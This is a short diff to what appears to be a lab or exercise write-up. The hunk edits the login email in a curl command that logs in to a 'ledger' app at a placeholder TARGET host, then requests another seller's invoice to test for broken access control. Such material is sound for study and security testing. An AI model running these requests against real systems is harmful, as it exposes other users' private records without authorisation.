@@ -20,7 +20,7 @@ Keep the login session in a cookie jar and request another seller's invoice:
 
 ```sh
 curl -i -c ledger.cookies \\
-  -d 'email=alex@ledger.local&password=ledger2026' \\
+  -d 'email=alex@ledger.ttp&password=ledger2026' \\
   http://TARGET:8000/login
 
 curl -i -b ledger.cookies http://TARGET:8000/invoice/2
